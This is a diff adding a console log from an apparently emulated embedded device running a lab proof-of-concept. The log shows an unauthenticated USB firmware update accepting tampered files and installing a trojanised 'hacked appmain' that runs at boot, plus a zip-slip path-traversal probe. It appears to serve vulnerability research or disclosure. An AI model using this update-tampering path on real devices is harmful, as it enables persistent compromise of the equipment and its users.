@@ -1,0 +1,260 @@
+[    0.012781] CPU0: Spectre v2: firmware did not set auxiliary control register IBE bit, system vulnerable
+[    0.073909] /cpus/cpu@0 missing clock-frequency property
+[    4.951395] devpts: called with bogus options
+mount: mounting none on /dev/pts failed: Invalid argument
+/etc/init.d/rcS: line 6: can't create /proc/sys/kernel/hotplug: nonexistent directory
+mount: mounting /dev/mmcblk0p1 on /mnt failed: No such device
+[    5.505513] 8192cu: version magic '2.6.30 preempt mod_unload ARMv5 ' should be '6.1.0-50-armmp SMP mod_unload modversions ARMv7 p2v8 '
+insmod: can't insert '/usr/share/udhcpc/8192cu.ko': invalid module format
+pName = /dev/platkey
+1, FUN:GuiDevOpen, ID:1, ERR:open()
+CreateKeypadDirect Err4!
+_MatrixObjectFill Err1!
+CreateMatrixDirect Err6!
+_MatrixObjectFill Err1!
+CreateMatrixDirect Err6!
+pName = /dev/event0
+2, FUN:GuiDevOpen, ID:1, ERR:open()
+CreateTouchpadDirect Err4!
+wrong parameter in GetTouchpadEvent
+Matrix not init
+ERROR:failed to open eeprom
+E2prom open failed
+Use default parameter...
+file of record open faile, create...
+config file of fiber open faile, create...
+pName = /dev/platbeep
+3, FUN:GuiDevOpen, ID:1, ERR:open()
+pName = /dev/platpga
+4, FUN:GuiDevOpen, ID:1, ERR:open()
+pName = /dev/platcam
+5, FUN:GuiDevOpen, ID:1, ERR:open()
+pName = /dev/platfrm
+6, FUN:GuiDevOpen, ID:1, ERR:open()
+pName = /dev/platenv
+7, FUN:GuiDevOpen, ID:1, ERR:open()
+pName = /dev/plathot
+8, FUN:GuiDevOpen, ID:1, ERR:open()
+pName = /dev/plathvt
+9, FUN:GuiDevOpen, ID:1, ERR:open()
+pName = /dev/platlcd
+10, FUN:GuiDevOpen, ID:1, ERR:open()
+pName = /dev/platled
+11, FUN:GuiDevOpen, ID:1, ERR:open()
+pName = /dev/platmot
+12, FUN:GuiDevOpen, ID:1, ERR:open()
+pName = /dev/platpwr
+13, FUN:GuiDevOpen, ID:1, ERR:open()
+FUN:open--can't open RTC dev
+RTC device open failed
+pName = /dev/plat
+14, FUN:GuiDevOpen, ID:1, ERR:open()
+RTC read: Dev not opened
+RTC device read failed
+/etc/init.d/rcS: line 16: ./usbkey: not found
+
+Please press Enter to activate this console. 
+/bin/sh: can't access tty; job control turned off
+/ # sh /lab/poc.sh
+__POC_BEGIN__
+== [A] guest + boot-partition stand-in /mnt (files exactly as an installed update leaves them)
+armv7l
+/media:
+total 28080
+-rw-r--r--    1 0        0         28750489 Jan  1  1970 Update.zip
+
+/mnt:
+total 54948
+-rw-r--r--    1 0        0         16979771 Jan  1  1970 F9_sw_D19.bin
+-rwxr-xr-x    1 0        0          3275528 Jan  1  1970 appmain
+-rw-r--r--    1 0        0            15797 Jan  1  1970 boot.bin
+-rw-r--r--    1 0        0           801474 Jan  1  1970 f9chip.bin
+-rw-r--r--    1 0        0         12309420 Jan  1  1970 image.bin
+-rwxr-xr-x    1 0        0           547636 Jan  1  1970 linuxcom
+-rw-r--r--    1 0        0         22325204 Jan  1  1970 res.zip
+drwxr-xr-x    2 0        0              100 Dec 28 20:07 usr
+
+/mnt/usr:
+total 56
+-rw-r--r--    1 0        0            29836 Jan  1  1970 Default.par
+----------    1 0        0            10064 Dec 28 20:07 fiber.bin
+----------    1 0        0             9216 Dec 28 20:07 sprecord.bin
+b54c375c85fdd42ef94f797c26fef1edf90e9b95b82d1245ce20b416fc7b9af0  /mnt/F9_sw_D19.bin
+59adbc598873fa76cb527be1bd86b60568f1317c640cb86000fac606447e7eaf  /mnt/appmain
+3a95f87c63da0e3da326d7dfc663f1f2898d82e2cccf6369f15aa12f1190fbea  /mnt/image.bin
+== [B] CONTROL: genuine appmain parses the GENUINE update file (CreateUpdateFile only)
+[lab-hook] loaded into /lab/appmain.genuine  [mode=parse]
+[lab-hook] literal at 0x2cd8e0: "create appmain"
+[lab-hook] ---- vendor output of CreateUpdateFile() @0x739fc ----
+read updatefile
+<Current files version>---<Updata files version>
+boot: 1.053---1.053
+image: 1.13---1.13
+usr: 1.59---1.59
+default.par: 1.130---1.130
+chip: 0.231---0.231
+linuxcom: 1.031---1.031
+create appmain
+[lab-hook] ---------------------------------------------------
+[lab-hook] CreateUpdateFile() returned 1
+[lab] exit=42
+total 3200
+-rwxr-xr-x    1 0        0          3275528 Dec 28 20:07 [1;32mappmain[0m
+== [C] the command btnConfirm_Click runs for the USB stick (0x71df8): unzip -o /media/Update.zip -d /mnt/
+Archive:  /media/Update.zip
+  inflating: F9_sw_D19.bin
+  inflating: res.zip
+[lab] unzip exit=0
+639cb59565b8b4b49104bc0ab424cefdc213ac3739ba3d17183afa771157df1b  /mnt/F9_sw_D19.bin
+== [D] POC variant A: genuine appmain parses the TAMPERED update file (every section changed, versions 9.999)
+[lab-hook] loaded into /lab/appmain.genuine  [mode=parse]
+[lab-hook] literal at 0x2cd8e0: "create appmain"
+[lab-hook] ---- vendor output of CreateUpdateFile() @0x739fc ----
+read updatefile
+<Current files version>---<Updata files version>
+boot: 1.053---9.999
+image: 1.13---9.999
+usr: 1.59---9.999
+default.par: 1.130---9.999
+chip: 0.231---9.999
+linuxcom: 1.031---9.999
+create boot.bin
+create image.bin
+create f9chip.bin
+create linuxcom
+create appmain
+create Default.par
+[lab-hook] ---------------------------------------------------
+[lab-hook] CreateUpdateFile() returned 1
+[lab] exit=42
+total 16592
+-rwxr-xr-x    1 0        0            29836 Dec 28 20:08 [1;32mDefault.par[0m
+-rwxr-xr-x    1 0        0          3275528 Dec 28 20:08 [1;32mappmain[0m
+-rwxr-xr-x    1 0        0            15797 Dec 28 20:07 [1;32mboot.bin[0m
+-rwxr-xr-x    1 0        0           801474 Dec 28 20:08 [1;32mf9chip.bin[0m
+-rwxr-xr-x    1 0        0         12309420 Dec 28 20:08 [1;32mimage.bin[0m
+-rwxr-xr-x    1 0        0           547636 Dec 28 20:08 [1;32mlinuxcom[0m
+556b0edd692e240734798c66ab7bd4459a3b11910ddc39ec18d78ea064c927d9  /tmp/boot.bin
+d221d41d4f9c773446a1f421b7098205453055c2583382ad8cdb6577453ab9c0  /tmp/image.bin
+cad0fb1af28bdd02187198321f88eb43073844646be72a727b45e8bdfe507d07  /tmp/f9chip.bin
+56703ed60bb229de8cba3b663058d2b7a5764a4ffff4f87dd75c7a8a46549345  /tmp/linuxcom
+892aacba1644969c49ec686020e69de8372326a63a9f622866068c28c7b25932  /tmp/appmain
+a191f1609af5563c23d0f87a96afccdb5b0cbc7cf58541175001f53273ff145c  /tmp/Default.par
+== [D2] POC variant B: only the appmain payload is trojanised, header + all version strings are the vendor's
+ 1 . 0 5 3 \0 \0 \0 1 . 1 3 \0 \0 \0 \0 1 . 5 9 \0 \0 \0 \0 1 . 1 3 0 \0 \0 \0 0 . 2 3 1 \0 \0 \0 1 . 0 3 1 \0 \0 \0 M I N I 4 S \0 \0
+[lab-hook] loaded into /lab/appmain.genuine  [mode=parse]
+[lab-hook] literal at 0x2cd8e0: "create appmain"
+[lab-hook] ---- vendor output of CreateUpdateFile() @0x739fc ----
+read updatefile
+<Current files version>---<Updata files version>
+boot: 1.053---1.053
+image: 1.13---1.13
+usr: 1.59---1.59
+default.par: 1.130---1.130
+chip: 0.231---0.231
+linuxcom: 1.031---1.031
+create appmain
+[lab-hook] ---------------------------------------------------
+[lab-hook] CreateUpdateFile() returned 1
+[lab] exit=42
+total 3200
+-rwxr-xr-x    1 0        0          3275528 Dec 28 20:08 [1;32mappmain[0m
+f0da9155d4acb0e73c5ca7c084344ea00a16f0824a0a4d64c7b78503d50a3657  /tmp/appmain
+== [E] POC: copy stage with the vendor CopyFile()/msystem() (the calls of btnConfirm_Click 0x72164-0x72390)
+[lab] exit=42
+[lab-hook] loaded into /lab/appmain.genuine  [mode=install]
+[lab-hook] literal at 0x2cd8e0: "create appmain"
+[lab-hook] ---- vendor output of CreateUpdateFile() @0x739fc ----
+read updatefile
+<Current files version>---<Updata files version>
+boot: 1.053---9.999
+image: 1.13---9.999
+usr: 1.59---9.999
+default.par: 1.130---9.999
+chip: 0.231---9.999
+linuxcom: 1.031---9.999
+create boot.bin
+create image.bin
+create f9chip.bin
+create linuxcom
+create appmain
+create Default.par
+[lab-hook] ---------------------------------------------------
+[lab-hook] CreateUpdateFile() returned 1
+[lab-hook] ---- copy stage: vendor CopyFile()/msystem() as in btnConfirm_Click ----
+killall: usbkey: no process killed
+killall: linuxcom: no process killed
+[lab-hook] msystem("killall usbkey linuxcom") -> 0
+[lab-hook] msystem("cp -f /tmp/appmain /mnt/") -> 0
+[lab-hook] CopyFile("/tmp/boot.bin", "/mnt/boot.bin") -> 1
+[lab-hook] CopyFile("/tmp/image.bin", "/mnt/image.bin") -> 1
+[lab-hook] CopyFile("/tmp/Default.par", "/mnt/usr/Default.par") -> 1
+[lab-hook] CopyFile("/tmp/f9chip.bin", "/mnt/f9chip.bin") -> 1
+[lab-hook] CopyFile("/tmp/linuxcom", "/mnt/linuxcom") -> 1
+Archive:  /mnt/res.zip
+[lab-hook] msystem("unzip -o /mnt/res.zip -d /mnt") -> 0
+[lab-hook] ---------------------------------------------------
+[lab] 907 'inflating:' lines of 'unzip -o /mnt/res.zip -d /mnt' elided
+/mnt:
+total 79692
+-rwxr-xr-x    1 0        0         11555930 Dec 28 20:08 F9_Vedio.avi
+-rw-r--r--    1 0        0         16979771 Dec 28 20:08 F9_sw_D19.bin
+-rwxr-xr-x    1 0        0          3275528 Dec 28 20:08 appmain
+-rw-r--r--    1 0        0            15797 Dec 28 20:08 boot.bin
+-rw-r--r--    1 0        0           801474 Dec 28 20:08 f9chip.bin
+-rw-r--r--    1 0        0         12309420 Dec 28 20:08 image.bin
+-rwxr-xr-x    1 0        0           547636 Dec 28 20:08 linuxcom
+-rwxr-xr-x    1 0        0           391736 Dec 28 20:08 logo.bmp
+-rwxr-xr-x    1 0        0         12445514 Dec 28 20:08 mplayer
+-rwxr-xr-x    1 0        0           391736 Dec 28 20:08 oem.bmp
+-rw-r--r--    1 0        0         22325204 Dec 28 20:07 res.zip
+-rwxr-xr-x    1 0        0           542775 Dec 28 20:08 usbkey
+drwxr-xr-x    3 0        0              160 Dec 28 20:08 usr
+
+/mnt/usr:
+total 144
+-rw-r--r--    1 0        0            29836 Dec 28 20:08 Default.par
+drwxrwxrwx    2 0        0               40 Dec 28 20:08 Record
+-rwxr-xr-x    1 0        0            40235 Dec 28 20:08 Tsone.bin
+-rwxr-xr-x    1 0        0            45872 Dec 28 20:08 Tstwo.bin
+----------    1 0        0            10064 Dec 28 20:07 fiber.bin
+----------    1 0        0             9216 Dec 28 20:07 sprecord.bin
+556b0edd692e240734798c66ab7bd4459a3b11910ddc39ec18d78ea064c927d9  /mnt/boot.bin
+d221d41d4f9c773446a1f421b7098205453055c2583382ad8cdb6577453ab9c0  /mnt/image.bin
+cad0fb1af28bdd02187198321f88eb43073844646be72a727b45e8bdfe507d07  /mnt/f9chip.bin
+56703ed60bb229de8cba3b663058d2b7a5764a4ffff4f87dd75c7a8a46549345  /mnt/linuxcom
+892aacba1644969c49ec686020e69de8372326a63a9f622866068c28c7b25932  /mnt/appmain
+3f32655f7871db21a697e2a3b914e1dfdfd21cdb0298c5c663033cdcdca29d95  /mnt/usr/Default.par
+9f50098a70955dbb611de9e12aa48d72da590711bb266577cb0f85e283ef2d77  /mnt/usbkey
+3ede008447b75975d3cf4bd32c166df385bdcf8f6b4d7ab6c45967186fa96db1  /mnt/mplayer
+== [F] POC: the appmain now on the boot partition is the attacker's file (rcS runs ./appmain from /mnt)
+[lab-hook] loaded into /mnt/appmain  [mode=parse]
+[lab-hook] literal at 0x2cd8e0: "hacked appmain"
+[lab-hook] ---- vendor output of CreateUpdateFile() @0x739fc ----
+read updatefile
+<Current files version>---<Updata files version>
+boot: 9.999---9.999
+image: 9.999---9.999
+usr: 9.999---9.999
+default.par: 1.130---9.999
+chip: 9.999---9.999
+linuxcom: 9.999---9.999
+hacked appmain
+create Default.par
+[lab-hook] ---------------------------------------------------
+[lab-hook] CreateUpdateFile() returned 1
+[lab] exit=42
+== [G] extra probe: busybox unzip path handling for the unauthenticated 'unzip -o <usb> -d /mnt/'
+Archive:  /lab/slip.zip
+  inflating: ../../lab/ZIPSLIP_PROBE
+[lab] unzip exit=0
+ls: /mnt/ZIPSLIP_PROBE: No such file or directory
+ls: /mnt/lab/ZIPSLIP_PROBE: No such file or directory
+ls: /ZIPSLIP_PROBE: No such file or directory
+-rw-------    1 0        0               15 Dec 28 20:08 [0;0m/lab/ZIPSLIP_PROBE[0m
+== [H] note: vendor busybox 'cp -f' over a running executable (appmain replaces /mnt/appmain while running)
+lrwxrwxrwx    1 0        0                0 Dec 28 20:08 [1;36m/proc/215/exe[0m -> [1;32m/tmp/zz[0m
+[lab] cp exit=0
+__POC_END__
+/ # sync; poweroff -f
+[   81.600392] reboot: Power down
